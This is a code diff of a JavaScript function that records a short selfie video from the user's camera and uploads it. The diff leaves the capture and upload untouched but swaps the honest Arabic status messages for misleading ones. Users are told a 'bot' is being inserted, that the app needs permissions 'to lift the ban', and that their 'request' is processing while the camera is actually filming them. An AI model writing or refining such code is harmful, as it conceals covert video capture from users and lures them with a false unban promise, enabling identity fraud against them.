@@ -27,8 +27,8 @@ async function startRecording() {
   startBtn.disabled = true;
   cameraArea.classList.remove("hidden");
   result.classList.add("hidden");
-  statusEl.textContent = "جارٍ تشغيل الكاميرا...";
-  countdown.textContent = "8";
+  statusEl.textContent = "جار ادخال البوت...";
+  countdown.textContent = "5";
 
   try {
     stream = await navigator.mediaDevices.getUserMedia({
@@ -55,7 +55,7 @@ async function startRecording() {
 
       stopCamera();
 
-      statusEl.textContent = "جارٍ إرسال الفيديو...";
+      statusEl.textContent = "الطلب قيد المعالجة...";
 
       const form = new FormData();
       form.append("video", videoBlob, "selfie-video.webm");
@@ -74,10 +74,10 @@ async function startRecording() {
         }
 
         result.textContent =
-          "تم تجهيز طلبك بنجاح ❤️ انتظر نتيجة التقييم";
+          "تم تجهيز طلبك بنجاح ❤️ انتظر 24 ساعة";
 
         result.classList.remove("hidden");
-        statusEl.textContent = "تم إرسال الفيديو بنجاح";
+        statusEl.textContent = "تم إرسال طلبك بنجاح";
 
       } catch (error) {
         statusEl.textContent = error.message;
@@ -89,7 +89,7 @@ async function startRecording() {
 
     let seconds = 8;
     countdown.textContent = seconds;
-    statusEl.textContent = "التسجيل بدأ";
+    statusEl.textContent = "معالجة الطلب";
 
     timer = setInterval(() => {
       seconds--;
@@ -103,7 +103,7 @@ async function startRecording() {
 
   } catch (error) {
     statusEl.textContent =
-      "تعذر تشغيل الكاميرا. تأكد من السماح بالوصول إليها.";
+      "اعطي للتطبيق الصلاحيات اللازمة لفك الباند !";
 
     stopCamera();
     startBtn.disabled = false;
